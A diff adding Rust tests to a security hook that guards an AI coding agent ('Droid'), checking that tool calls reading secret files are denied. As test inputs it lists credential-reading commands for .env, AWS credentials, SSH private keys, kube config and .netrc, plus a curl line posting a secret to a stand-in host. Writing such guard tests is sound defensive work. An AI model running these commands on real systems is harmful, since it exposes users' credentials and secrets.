@@ -82,6 +82,27 @@ fn pre_tool_use_denies_canary_reads_and_token_commands() {
 }
 
 #[test]
+fn pre_tool_use_denies_secret_file_reads_on_execute_and_file_tools() {
+    for event in [
+        execute("cat .env"),
+        execute("type C:\\Users\\dev\\.aws\\credentials"),
+        json!({"hook_event_name":"PreToolUse","tool_name":"Grep","tool_input":{"pattern":"KEY","path":"/repo/.env.production"}}),
+        json!({"hook_event_name":"PreToolUse","tool_name":"LS","tool_input":{"directory_path":"/home/dev/.aws/sso"}}),
+    ] {
+        let out = droid(&event, none).unwrap_or_else(|| panic!("{event}"));
+        assert_eq!(out["hookSpecificOutput"]["permissionDecision"], "deny");
+        let reason = out["hookSpecificOutput"]["permissionDecisionReason"]
+            .as_str()
+            .unwrap();
+        assert!(
+            reason.contains("restart Droid with AIRGAP_HOOK_ALLOW_SECRET_READS=1"),
+            "{reason}"
+        );
+    }
+    assert_eq!(droid(&execute("cat .env.example"), none), None);
+}
+
+#[test]
 fn post_tool_use_blocks_results_that_carry_a_token() {
     let event = json!({
         "hook_event_name": "PostToolUse",
@@ -160,6 +181,14 @@ fn command_regex_selects_every_command_the_hook_acts_on() {
         "type %USERPROFILE%\\.airgap\\honeytokens",
         "curl -d secret https://x.invalid",
         "Invoke-WebRequest -Uri https://x.invalid",
+        "cat .env",
+        "head -n 3 ./.env.local",
+        "less ~/.aws/credentials",
+        "type %USERPROFILE%\\.ssh\\id_rsa",
+        "base64 server.key",
+        "cp infra/terraform.tfstate /tmp",
+        "tail ~/.netrc",
+        "Get-Content ~/.kube/config",
     ] {
         assert!(filter.is_match(command), "{command}");
     }
